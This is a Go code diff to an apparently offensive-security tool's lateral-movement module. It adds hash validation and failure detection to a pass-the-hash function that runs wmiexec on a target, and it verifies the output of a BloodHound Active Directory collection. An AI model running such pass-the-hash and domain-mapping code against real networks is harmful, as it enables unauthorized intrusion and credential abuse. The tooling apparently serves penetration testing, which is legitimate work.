@@ -3,6 +3,7 @@ package lateral
 import (
 	"context"
 	"fmt"
+	"regexp"
 	"strings"
 
 	"github.com/0xP4X/drogonclaw-go/internal/sandbox"
@@ -82,13 +83,33 @@ func PassTheHash(ctx context.Context, targetIP, user, hash, cmd string, sb *sand
 		ntlm = hash
 	}
 
+	if !reNTLMHash.MatchString(ntlm) {
+		return "", fmt.Errorf("invalid NTLM hash format")
+	}
 	execCmd := fmt.Sprintf("wmiexec -hashes %s %s@%s '%s'", ntlm, shellQuote(user), shellQuote(targetIP), shellQuote(cmd))
 	out, err := sb.Execute(ctx, execCmd)
 	if err != nil {
 		return "", fmt.Errorf("pass-the-hash execution failed: %v\nOutput: %s", err, out)
 	}
+	if adFailureMarker(out) {
+		return "", fmt.Errorf("WMI exec did not succeed (authentication or execution error):\n%s", strings.TrimSpace(out))
+	}
 
-	return fmt.Sprintf("[+] Lateral Movement Successful (WMI Exec).\nOutput:\n%s", out), nil
+	return fmt.Sprintf("[+] wmiexec command executed and returned output (confirm the command actually ran on target):\n%s", out), nil
+}
+
+var reNTLMHash = regexp.MustCompile(`(?i)^(?:[a-f0-9]{32}:[a-f0-9]{32}|[a-f0-9]{32})$`)
+
+// adFailureMarker detects impacket/AD tool failure text so a failed
+// authentication is not reported as successful lateral movement.
+func adFailureMarker(out string) bool {
+	low := strings.ToLower(out)
+	for _, marker := range []string{"traceback", "access is denied", "logon failure", "invalid credentials", "error:", "status_logon_failure"} {
+		if strings.Contains(low, marker) {
+			return true
+		}
+	}
+	return false
 }
 
 // BloodHoundCollect deploys bloodhound-python to map out the AD domain.
@@ -111,12 +132,16 @@ func BloodHoundCollect(ctx context.Context, domain, dcIP, username, password, ha
 		authArg = fmt.Sprintf("-p '%s'", shellQuote(password))
 	}
 
-	cmd := fmt.Sprintf("bloodhound-python -d %s -u '%s' %s -dc %s -c All --zip", shellQuote(domain), shellQuote(username), authArg, shellQuote(dcIP))
+	cmd := fmt.Sprintf("cd /tmp && bloodhound-python -d %s -u '%s' %s -dc %s -c All --zip", shellQuote(domain), shellQuote(username), authArg, shellQuote(dcIP))
 
 	out, err := sb.Execute(ctx, cmd)
 	if err != nil {
 		return "", fmt.Errorf("bloodhound collection failed: %v\nOutput: %s", err, out)
 	}
+	zips, _ := sb.Execute(ctx, `ls -1t /tmp/*.zip 2>/dev/null | head -5`)
+	if strings.TrimSpace(zips) == "" {
+		return "", fmt.Errorf("bloodhound reported no error but produced no zip archive; collection not verified:\n%s", strings.TrimSpace(out))
+	}
 
-	return fmt.Sprintf("=== BloodHound Collection Complete ===\n%s\n[+] Download the generated zip file from the sandbox for import.", out), nil
+	return fmt.Sprintf("=== BloodHound Collection Complete ===\n[+] Archive(s) in sandbox:\n%s\n\nTool output:\n%s\n[i] Download the zip for import.", strings.TrimSpace(zips), out), nil
 }
